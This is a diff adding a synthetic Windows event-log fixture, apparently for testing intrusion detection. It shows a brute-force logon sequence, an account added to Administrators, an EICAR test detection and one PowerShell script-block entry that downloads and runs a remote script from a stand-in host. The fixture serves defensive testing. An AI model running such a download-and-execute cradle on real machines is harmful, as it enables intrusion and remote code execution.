@@ -1,0 +1,19 @@
+{"Computer": "WS01", "EventID": 4624, "IpAddress": "10.0.0.21", "LogonType": "2", "TargetUserName": "alice", "TimeCreated": "2026-12-09T09:01:00Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:30:00Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:30:03Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:30:06Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:30:09Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:30:12Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:30:15Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:30:18Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:30:21Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:30:24Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:30:27Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:30:30Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:30:33Z"}
+{"Computer": "WS01", "EventID": 4625, "IpAddress": "198.51.100.7", "SubStatus": "0xC0000072", "TargetUserName": "olduser", "TimeCreated": "2026-12-09T10:35:00Z"}
+{"Computer": "WS01", "EventID": 4624, "IpAddress": "198.51.100.7", "LogonType": "3", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:36:00Z"}
+{"Computer": "WS01", "EventID": 4104, "ScriptBlockText": "powershell -nop -w hidden -enc SQBFAFgA; IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.200/p.ps1')", "TargetUserName": "svc_backup", "TimeCreated": "2026-12-09T10:40:00Z"}
+{"Computer": "WS01", "EventID": 4104, "ScriptBlockText": "Get-ChildItem C:\\Reports | Sort-Object Length", "TargetUserName": "alice", "TimeCreated": "2026-12-09T10:41:00Z"}
+{"Computer": "WS01", "EventID": 4732, "GroupName": "Administrators", "TargetUserName": "mallory", "TimeCreated": "2026-12-09T10:42:00Z"}
+{"Computer": "WS01", "EventID": 1116, "Message": "Malware detected: Trojan:Win32/Simulated (EICAR test)", "TimeCreated": "2026-12-09T10:45:00Z"}
